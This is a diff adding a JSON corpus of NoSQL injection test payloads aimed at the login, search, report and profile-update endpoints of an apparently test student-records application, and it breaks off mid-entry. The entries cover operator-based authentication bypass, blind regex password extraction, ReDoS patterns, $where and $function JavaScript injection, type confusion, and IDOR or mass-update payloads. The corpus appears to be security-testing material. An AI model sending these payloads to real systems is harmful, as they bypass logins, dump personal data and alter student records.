@@ -1,0 +1,1855 @@
+[
+ {
+  "id": "OP01",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$ne": null
+   }
+  },
+  "note": "auth bypass admin $ne"
+ },
+ {
+  "id": "OP02",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$ne": ""
+   }
+  },
+  "note": "auth bypass admin $ne"
+ },
+ {
+  "id": "OP03",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$gt": ""
+   }
+  },
+  "note": "auth bypass admin $gt"
+ },
+ {
+  "id": "OP04",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$exists": true
+   }
+  },
+  "note": "auth bypass admin $exists"
+ },
+ {
+  "id": "OP05",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$nin": [
+     "x"
+    ]
+   }
+  },
+  "note": "auth bypass admin $nin"
+ },
+ {
+  "id": "OP06",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "registrar",
+   "password": {
+    "$ne": null
+   }
+  },
+  "note": "auth bypass registrar $ne"
+ },
+ {
+  "id": "OP07",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "registrar",
+   "password": {
+    "$ne": ""
+   }
+  },
+  "note": "auth bypass registrar $ne"
+ },
+ {
+  "id": "OP08",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "registrar",
+   "password": {
+    "$gt": ""
+   }
+  },
+  "note": "auth bypass registrar $gt"
+ },
+ {
+  "id": "OP09",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "registrar",
+   "password": {
+    "$exists": true
+   }
+  },
+  "note": "auth bypass registrar $exists"
+ },
+ {
+  "id": "OP10",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "registrar",
+   "password": {
+    "$nin": [
+     "x"
+    ]
+   }
+  },
+  "note": "auth bypass registrar $nin"
+ },
+ {
+  "id": "OP11",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$ne": null
+   }
+  },
+  "note": "auth bypass s000002 $ne"
+ },
+ {
+  "id": "OP12",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$ne": ""
+   }
+  },
+  "note": "auth bypass s000002 $ne"
+ },
+ {
+  "id": "OP13",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$gt": ""
+   }
+  },
+  "note": "auth bypass s000002 $gt"
+ },
+ {
+  "id": "OP14",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$exists": true
+   }
+  },
+  "note": "auth bypass s000002 $exists"
+ },
+ {
+  "id": "OP15",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$nin": [
+     "x"
+    ]
+   }
+  },
+  "note": "auth bypass s000002 $nin"
+ },
+ {
+  "id": "OP16",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": {
+    "$ne": null
+   },
+   "password": {
+    "$ne": null
+   }
+  },
+  "note": "login as first user"
+ },
+ {
+  "id": "OP17",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": {
+    "$in": [
+     "admin",
+     "root"
+    ]
+   },
+   "password": {
+    "$ne": 1
+   }
+  },
+  "note": "$in admin"
+ },
+ {
+  "id": "OP18",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": {
+    "$gt": ""
+   },
+   "password": {
+    "$gt": ""
+   }
+  },
+  "note": "both $gt"
+ },
+ {
+  "id": "OP19",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$type": "string"
+   }
+  },
+  "note": "$type"
+ },
+ {
+  "id": "OP20",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$not": {
+     "$eq": "x"
+    }
+   }
+  },
+  "note": "$not"
+ },
+ {
+  "id": "OP21",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$gte": " "
+   }
+  },
+  "note": "$gte"
+ },
+ {
+  "id": "OP22",
+  "group": "operator_injection",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$lt": "~"
+   }
+  },
+  "note": "$lt"
+ },
+ {
+  "id": "OP23",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": {
+    "$ne": null
+   }
+  },
+  "note": "dump via name $ne"
+ },
+ {
+  "id": "OP24",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": {
+    "$gt": ""
+   }
+  },
+  "note": "dump via name $gt"
+ },
+ {
+  "id": "OP25",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": {
+    "$exists": true
+   }
+  },
+  "note": "dump via name $exists"
+ },
+ {
+  "id": "OP26",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": {
+    "$nin": []
+   }
+  },
+  "note": "dump via name $nin"
+ },
+ {
+  "id": "OP27",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": {
+    "$type": 2
+   }
+  },
+  "note": "dump via name $type"
+ },
+ {
+  "id": "OP28",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": {
+    "$not": {
+     "$eq": "Zqxj Nomatch"
+    }
+   }
+  },
+  "note": "dump via name $not"
+ },
+ {
+  "id": "OP29",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": "Zqxj Nomatch",
+   "filters": {
+    "name": {
+     "$exists": true
+    }
+   }
+  },
+  "note": "filter override"
+ },
+ {
+  "id": "OP30",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$or": [
+     {
+      "name": "Zqxj Nomatch"
+     },
+     {
+      "gpa": {
+       "$gte": 0
+      }
+     }
+    ]
+   }
+  },
+  "note": "$or"
+ },
+ {
+  "id": "OP31",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "programme": {
+    "$ne": "x"
+   }
+  },
+  "note": "programme $ne"
+ },
+ {
+  "id": "OP32",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "programme": {
+    "$in": [
+     "Data Science",
+     "Psychology"
+    ]
+   },
+   "name": {
+    "$gt": ""
+   }
+  },
+  "note": "$in"
+ },
+ {
+  "id": "OP33",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": "Zqxj Nomatch",
+   "filters": {
+    "name": {
+     "$ne": "Zqxj Nomatch"
+    }
+   },
+   "fields": [
+    "email",
+    "phone"
+   ]
+  },
+  "note": "override+private fields"
+ },
+ {
+  "id": "OP34",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$nor": [
+     {
+      "name": "Zqxj Nomatch"
+     }
+    ]
+   }
+  },
+  "note": "$nor"
+ },
+ {
+  "id": "OP35",
+  "group": "operator_injection",
+  "endpoint": "/search",
+  "body": {
+   "name": "Zqxj Nomatch",
+   "filters": {
+    "name": {
+     "$nin": [
+      "Zqxj Nomatch"
+     ]
+    }
+   }
+  },
+  "note": "$nin override"
+ },
+ {
+  "id": "RE01",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^A"
+   }
+  },
+  "note": "blind char-by-char extraction, prefix 1"
+ },
+ {
+  "id": "RE02",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^Ad"
+   }
+  },
+  "note": "blind char-by-char extraction, prefix 2"
+ },
+ {
+  "id": "RE03",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^Adm"
+   }
+  },
+  "note": "blind char-by-char extraction, prefix 3"
+ },
+ {
+  "id": "RE04",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^Adm1"
+   }
+  },
+  "note": "blind char-by-char extraction, prefix 4"
+ },
+ {
+  "id": "RE05",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^Adm1n"
+   }
+  },
+  "note": "blind char-by-char extraction, prefix 5"
+ },
+ {
+  "id": "RE06",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^Adm1n!"
+   }
+  },
+  "note": "blind char-by-char extraction, prefix 6"
+ },
+ {
+  "id": "RE07",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$regex": "^1"
+   }
+  },
+  "note": "victim prefix 1"
+ },
+ {
+  "id": "RE08",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$regex": "^1V"
+   }
+  },
+  "note": "victim prefix 2"
+ },
+ {
+  "id": "RE09",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$regex": "^1Vj"
+   }
+  },
+  "note": "victim prefix 3"
+ },
+ {
+  "id": "RE10",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "s000002",
+   "password": {
+    "$regex": "^1VjA"
+   }
+  },
+  "note": "victim prefix 4"
+ },
+ {
+  "id": "RE11",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": {
+    "$regex": "^adm"
+   },
+   "password": {
+    "$regex": ".*"
+   }
+  },
+  "note": "user+pw regex"
+ },
+ {
+  "id": "RE12",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": {
+    "$regex": "^reg"
+   },
+   "password": {
+    "$regex": "^."
+   }
+  },
+  "note": "registrar regex"
+ },
+ {
+  "id": "RE13",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^.{16}$"
+   }
+  },
+  "note": "length oracle"
+ },
+ {
+  "id": "RE14",
+  "group": "regex_extraction",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {
+    "$regex": "^[A-Z]"
+   }
+  },
+  "note": "charset oracle"
+ },
+ {
+  "id": "RE15",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": ".*"
+  },
+  "note": "raw regex string .*"
+ },
+ {
+  "id": "RE16",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "^."
+  },
+  "note": "raw regex string ^."
+ },
+ {
+  "id": "RE17",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "a|e"
+  },
+  "note": "raw regex string a|e"
+ },
+ {
+  "id": "RE18",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "[a-z]"
+  },
+  "note": "raw regex string [a-z]"
+ },
+ {
+  "id": "RE19",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "^[A-M]"
+  },
+  "note": "raw regex string ^[A-M]"
+ },
+ {
+  "id": "RE20",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": ".+"
+  },
+  "note": "raw regex string .+"
+ },
+ {
+  "id": "RE21",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "(?i)j.*"
+  },
+  "note": "raw regex string (?i)j.*"
+ },
+ {
+  "id": "RE22",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "\\w+"
+  },
+  "note": "raw regex string \\w+"
+ },
+ {
+  "id": "RE23",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "^\\S+ \\S+$"
+  },
+  "note": "raw regex string ^\\S+ \\S+$"
+ },
+ {
+  "id": "RE24",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "^(?!Zqxj)"
+  },
+  "note": "raw regex string ^(?!Zqxj)"
+ },
+ {
+  "id": "RE25",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": ".*",
+   "fields": [
+    "email",
+    "phone",
+    "gpa"
+   ]
+  },
+  "note": "regex + private fields"
+ },
+ {
+  "id": "RE26",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": {
+    "$regex": ".*"
+   }
+  },
+  "note": "$regex object"
+ },
+ {
+  "id": "RE27",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "email": {
+     "$regex": "^s0000"
+    }
+   },
+   "fields": [
+    "email"
+   ]
+  },
+  "note": "email regex leak"
+ },
+ {
+  "id": "RE28",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "^(([a-z])+.)+[A-Z]([a-z])+$"
+  },
+  "note": "ReDoS pattern"
+ },
+ {
+  "id": "RE29",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "name": "(a|aa)+$"
+  },
+  "note": "ReDoS alternation"
+ },
+ {
+  "id": "RE30",
+  "group": "regex_extraction",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "address": {
+     "$regex": "Selangor|Kuala"
+    }
+   },
+   "fields": [
+    "address"
+   ]
+  },
+  "note": "address regex leak"
+ },
+ {
+  "id": "JS01",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || true"
+  },
+  "note": "$where string concat: 5 || true"
+ },
+ {
+  "id": "JS02",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || 1==1"
+  },
+  "note": "$where string concat: 5 || 1==1"
+ },
+ {
+  "id": "JS03",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || this.name.length > 0"
+  },
+  "note": "$where string concat: 5 || this.name.length > 0"
+ },
+ {
+  "id": "JS04",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || this.email.match(/s0/)"
+  },
+  "note": "$where string concat: 5 || this.email.match(/s0/)"
+ },
+ {
+  "id": "JS05",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || this.gpa >= 0"
+  },
+  "note": "$where string concat: 5 || this.gpa >= 0"
+ },
+ {
+  "id": "JS06",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || Object.keys(this).length > 0"
+  },
+  "note": "$where string concat: 5 || Object.keys(this).length > 0"
+ },
+ {
+  "id": "JS07",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || (function(){return true})()"
+  },
+  "note": "$where string concat: 5 || (function(){return true})()"
+ },
+ {
+  "id": "JS08",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || this.status == 'active'"
+  },
+  "note": "$where string concat: 5 || this.status == 'active'"
+ },
+ {
+  "id": "JS09",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || !false"
+  },
+  "note": "$where string concat: 5 || !false"
+ },
+ {
+  "id": "JS10",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || this.year > 0"
+  },
+  "note": "$where string concat: 5 || this.year > 0"
+ },
+ {
+  "id": "JS11",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || sleep(2) || false"
+  },
+  "note": "$where string concat: 5 || sleep(2) || false"
+ },
+ {
+  "id": "JS12",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || (function(){var d=new Date();while(new Date()-d<2){};return false})()"
+  },
+  "note": "$where string concat: 5 || (function(){var d=new Date();while(new Date()-d<2){};return false})()"
+ },
+ {
+  "id": "JS13",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || this.constructor.constructor('return true')()"
+  },
+  "note": "$where string concat: 5 || this.constructor.constructor('return true')()"
+ },
+ {
+  "id": "JS14",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || [1].length"
+  },
+  "note": "$where string concat: 5 || [1].length"
+ },
+ {
+  "id": "JS15",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || typeof this === 'object'"
+  },
+  "note": "$where string concat: 5 || typeof this === 'object'"
+ },
+ {
+  "id": "JS16",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || this.password != null"
+  },
+  "note": "$where string concat: 5 || this.password != null"
+ },
+ {
+  "id": "JS17",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "5 || 'a'=='a'"
+  },
+  "note": "$where string concat: 5 || 'a'=='a'"
+ },
+ {
+  "id": "JS18",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "-1"
+  },
+  "note": "$where string concat: -1"
+ },
+ {
+  "id": "JS19",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$or": [
+     {
+      "$where": "true"
+     },
+     {
+      "name": "Zqxj Nomatch"
+     }
+    ]
+   }
+  },
+  "note": "$where key injection: true"
+ },
+ {
+  "id": "JS20",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$or": [
+     {
+      "$where": "this.gpa >= 0"
+     },
+     {
+      "name": "Zqxj Nomatch"
+     }
+    ]
+   }
+  },
+  "note": "$where key injection: this.gpa >= 0"
+ },
+ {
+  "id": "JS21",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$or": [
+     {
+      "$where": "function(){return true}"
+     },
+     {
+      "name": "Zqxj Nomatch"
+     }
+    ]
+   }
+  },
+  "note": "$where key injection: function(){return true}"
+ },
+ {
+  "id": "JS22",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$or": [
+     {
+      "$where": "sleep(2) || true"
+     },
+     {
+      "name": "Zqxj Nomatch"
+     }
+    ]
+   }
+  },
+  "note": "$where key injection: sleep(2) || true"
+ },
+ {
+  "id": "JS23",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$or": [
+     {
+      "$where": "this.name.match(/^A/)"
+     },
+     {
+      "name": "Zqxj Nomatch"
+     }
+    ]
+   }
+  },
+  "note": "$where key injection: this.name.match(/^A/)"
+ },
+ {
+  "id": "JS24",
+  "group": "js_where_injection",
+  "endpoint": "/search",
+  "body": {
+   "filters": {
+    "$or": [
+     {
+      "$where": "Object.keys(this).length > 3"
+     },
+     {
+      "name": "Zqxj Nomatch"
+     }
+    ]
+   }
+  },
+  "note": "$where key injection: Object.keys(this).length > 3"
+ },
+ {
+  "id": "JS25",
+  "group": "js_where_injection",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$addFields": {
+      "x": {
+       "$function": {
+        "body": "function(){return 'PWN'}",
+        "args": [],
+        "lang": "js"
+       }
+      }
+     }
+    }
+   ]
+  },
+  "note": "$function"
+ },
+ {
+  "id": "JS26",
+  "group": "js_where_injection",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$match": {
+      "$where": "true"
+     }
+    }
+   ]
+  },
+  "note": "$where in $match"
+ },
+ {
+  "id": "JS27",
+  "group": "js_where_injection",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$project": {
+      "x": {
+       "$function": {
+        "body": "function(){sleep(2); return 'PWN'}",
+        "args": [],
+        "lang": "js"
+       }
+      }
+     }
+    }
+   ]
+  },
+  "note": "$function sleep"
+ },
+ {
+  "id": "JS28",
+  "group": "js_where_injection",
+  "endpoint": "/report",
+  "body": {
+   "group_by": "programme",
+   "stages": [
+    {
+     "$group": {
+      "_id": null,
+      "x": {
+       "$accumulator": {
+        "init": "function(){return 'PWN'}",
+        "accumulate": "function(s){return s}",
+        "accumulateArgs": [],
+        "merge": "function(a,b){return a}",
+        "lang": "js"
+       }
+      }
+     }
+    }
+   ]
+  },
+  "note": "$accumulator"
+ },
+ {
+  "id": "JS29",
+  "group": "js_where_injection",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$addFields": {
+      "x": {
+       "$function": {
+        "body": "function(){return typeof db}",
+        "args": [],
+        "lang": "js"
+       }
+      }
+     }
+    }
+   ]
+  },
+  "note": "$function env probe"
+ },
+ {
+  "id": "JS30",
+  "group": "js_where_injection",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$addFields": {
+      "x": {
+       "$function": {
+        "body": "function(){return 'PWN'+Math.random()}",
+        "args": [],
+        "lang": "js"
+       }
+      }
+     }
+    }
+   ]
+  },
+  "note": "$function rand"
+ },
+ {
+  "id": "TY01",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": []
+  },
+  "note": "password as list"
+ },
+ {
+  "id": "TY02",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": [
+    "x"
+   ]
+  },
+  "note": "password as list"
+ },
+ {
+  "id": "TY03",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": 123
+  },
+  "note": "password as int"
+ },
+ {
+  "id": "TY04",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": true
+  },
+  "note": "password as bool"
+ },
+ {
+  "id": "TY05",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": null
+  },
+  "note": "password as NoneType"
+ },
+ {
+  "id": "TY06",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": {}
+  },
+  "note": "password as dict"
+ },
+ {
+  "id": "TY07",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": 0
+  },
+  "note": "password as int"
+ },
+ {
+  "id": "TY08",
+  "group": "type_confusion",
+  "endpoint": "/login",
+  "body": {
+   "username": "admin",
+   "password": 1.5
+  },
+  "note": "password as float"
+ },
+ {
+  "id": "TY09",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "email": 12345
+   }
+  },
+  "note": "wrong type/format {'email': 12345}"
+ },
+ {
+  "id": "TY10",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "email": [
+     "a@b.com"
+    ]
+   }
+  },
+  "note": "wrong type/format {'email': ['a@b.com']}"
+ },
+ {
+  "id": "TY11",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "email": {
+     "x": 1
+    }
+   }
+  },
+  "note": "wrong type/format {'email': {'x': 1}}"
+ },
+ {
+  "id": "TY12",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "email": "not-an-email"
+   }
+  },
+  "note": "wrong type/format {'email': 'not-an-email'}"
+ },
+ {
+  "id": "TY13",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "phone": true
+   }
+  },
+  "note": "wrong type/format {'phone': True}"
+ },
+ {
+  "id": "TY14",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "phone": 1.5
+   }
+  },
+  "note": "wrong type/format {'phone': 1.5}"
+ },
+ {
+  "id": "TY15",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "phone": "call me"
+   }
+  },
+  "note": "wrong type/format {'phone': 'call me'}"
+ },
+ {
+  "id": "TY16",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "address": []
+   }
+  },
+  "note": "wrong type/format {'address': []}"
+ },
+ {
+  "id": "TY17",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "address": {
+     "a": 1
+    }
+   }
+  },
+  "note": "wrong type/format {'address': {'a': 1}}"
+ },
+ {
+  "id": "TY18",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "address": null
+   }
+  },
+  "note": "wrong type/format {'address': None}"
+ },
+ {
+  "id": "TY19",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "address": ""
+   }
+  },
+  "note": "wrong type/format {'address': ''}"
+ },
+ {
+  "id": "TY20",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "email": null
+   }
+  },
+  "note": "wrong type/format {'email': None}"
+ },
+ {
+  "id": "TY21",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "phone": [
+     "+60"
+    ]
+   }
+  },
+  "note": "wrong type/format {'phone': ['+60']}"
+ },
+ {
+  "id": "TY22",
+  "group": "type_confusion",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "address": 42
+   }
+  },
+  "note": "wrong type/format {'address': 42}"
+ },
+ {
+  "id": "TY23",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": "abc"
+  },
+  "note": "search type {'min_gpa': 'abc'}"
+ },
+ {
+  "id": "TY24",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": []
+  },
+  "note": "search type {'min_gpa': []}"
+ },
+ {
+  "id": "TY25",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "name": 123
+  },
+  "note": "search type {'name': 123}"
+ },
+ {
+  "id": "TY26",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "name": []
+  },
+  "note": "search type {'name': []}"
+ },
+ {
+  "id": "TY27",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "name": true
+  },
+  "note": "search type {'name': True}"
+ },
+ {
+  "id": "TY28",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "programme": []
+  },
+  "note": "search type {'programme': []}"
+ },
+ {
+  "id": "TY29",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": {
+    "x": 1
+   }
+  },
+  "note": "search type {'min_gpa': {'x': 1}}"
+ },
+ {
+  "id": "TY30",
+  "group": "type_confusion",
+  "endpoint": "/search",
+  "body": {
+   "min_gpa": true
+  },
+  "note": "search type {'min_gpa': True}"
+ },
+ {
+  "id": "PR01",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000002",
+   "updates": {
+    "email": "pwned@evil.com"
+   }
+  },
+  "note": "IDOR update S000002"
+ },
+ {
+  "id": "PR02",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000003",
+   "updates": {
+    "email": "pwned@evil.com"
+   }
+  },
+  "note": "IDOR update S000003"
+ },
+ {
+  "id": "PR03",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000004",
+   "updates": {
+    "email": "pwned@evil.com"
+   }
+  },
+  "note": "IDOR update S000004"
+ },
+ {
+  "id": "PR04",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000005",
+   "updates": {
+    "email": "pwned@evil.com"
+   }
+  },
+  "note": "IDOR update S000005"
+ },
+ {
+  "id": "PR05",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000006",
+   "updates": {
+    "email": "pwned@evil.com"
+   }
+  },
+  "note": "IDOR update S000006"
+ },
+ {
+  "id": "PR06",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": {
+    "$ne": ""
+   },
+   "updates": {
+    "phone": "+60 00-000 0000"
+   }
+  },
+  "note": "mass update $ne"
+ },
+ {
+  "id": "PR07",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": {
+    "$gt": ""
+   },
+   "updates": {
+    "phone": "+60 00-000 0000"
+   }
+  },
+  "note": "mass update $gt"
+ },
+ {
+  "id": "PR08",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": {
+    "$regex": "^S00000"
+   },
+   "updates": {
+    "phone": "+60 00-000 0000"
+   }
+  },
+  "note": "mass update $regex"
+ },
+ {
+  "id": "PR09",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "gpa": 4.0
+   }
+  },
+  "note": "mass assignment {'gpa': 4.0}"
+ },
+ {
+  "id": "PR10",
